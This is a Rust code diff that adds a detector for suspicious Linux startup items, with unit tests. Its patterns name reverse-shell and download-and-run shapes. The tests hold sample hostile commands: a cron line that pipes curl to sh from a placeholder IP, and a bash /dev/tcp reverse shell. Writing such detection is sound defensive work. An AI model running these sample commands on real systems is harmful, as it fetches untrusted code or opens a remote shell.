@@ -160,6 +160,38 @@ pub fn worst(v: &[Sign]) -> Option<Level> {
     })
 }
 
+/// Hidden directories that hold ordinary per-user configuration: not a sign by themselves.
+const USUAL_DOT: [&str; 8] = [".config", ".local", ".ssh", ".bashrc", ".profile", ".bash_profile", ".zshrc", ".xprofile"];
+
+/// Signs on a startup item, from its command, file and detail text: a program in a temporary
+/// or unusual hidden directory, or the shapes of a download-and-run or a reverse shell
+/// (ATT&CK T1053.003 for cron, T1546.004 for shell profiles, T1059.004 for the shell).
+pub fn startup_signs(text: &str) -> Vec<String> {
+    let mut v = Vec::new();
+    let t = text.to_lowercase();
+    if TEMP.iter().any(|d| t.contains(d)) {
+        v.push("runs something from a temporary directory (/tmp, /var/tmp, /dev/shm)".to_string());
+    }
+    // a path component that starts with a dot and isn't one of the usual ones
+    let odd_dot = t.split(|c: char| c.is_whitespace() || c == '"' || c == '\'' || c == '=').filter(|w| w.starts_with('/')).any(|w| {
+        w.split('/').any(|seg| seg.len() > 1 && seg.starts_with('.') && seg != ".." && !USUAL_DOT.contains(&seg) && !seg.starts_with(".config"))
+    });
+    if odd_dot {
+        v.push("uses a hidden directory or file (a name starting with a dot)".to_string());
+    }
+    let piped = |a: &str| t.contains(a) && (t.contains("| sh") || t.contains("|sh") || t.contains("| bash") || t.contains("|bash"));
+    if piped("curl ") || piped("wget ") {
+        v.push("downloads something and runs it straight away (curl or wget piped to a shell)".to_string());
+    }
+    if t.contains("base64 -d") || t.contains("base64 --decode") {
+        v.push("decodes base64 to run it: a way to hide a command".to_string());
+    }
+    if t.contains("/dev/tcp/") || t.contains("/dev/udp/") || t.contains("nc -e") || t.contains("ncat -e") || t.contains("bash -i") || t.contains("sh -i >&") {
+        v.push("has the shape of a reverse shell (/dev/tcp, nc -e, an interactive shell redirected)".to_string());
+    }
+    v
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -234,5 +266,18 @@ mod tests {
         assert_eq!(one(800), (Level::Info, "T1205.002"), "dhclient's packet socket is expected");
         assert_eq!(one(900), (Level::Review, "T1205.002"));
         assert_eq!(worst(&s(900)), Some(Level::Review));
+    }
+
+    /// Startup items: temporary and odd hidden paths, download-and-run, base64, reverse shells;
+    /// ordinary items and the usual dot directories give nothing.
+    #[test]
+    fn startup_item_signs() {
+        assert!(startup_signs("/etc/cron.d/backup: 0 3 * * * root /usr/local/bin/backup.sh").is_empty());
+        assert!(startup_signs("/home/alice/.config/autostart/nextcloud.desktop: Exec=nextcloud").is_empty());
+        assert_eq!(startup_signs("* * * * * root /dev/shm/.x/kdevtmpfsi").len(), 2, "temp dir and hidden");
+        assert_eq!(startup_signs("@reboot curl -fsSL http://198.51.100.9/i.sh | sh"), ["downloads something and runs it straight away (curl or wget piped to a shell)"]);
+        assert_eq!(startup_signs("echo Y3VybA== | base64 -d | sh").len(), 1);
+        assert_eq!(startup_signs("bash -i >& /dev/tcp/198.51.100.9/4444 0>&1").len(), 1);
+        assert_eq!(startup_signs("/etc/profile.d/x.sh: /usr/lib/.cache-helper/run").len(), 1, "an odd hidden directory");
     }
 }
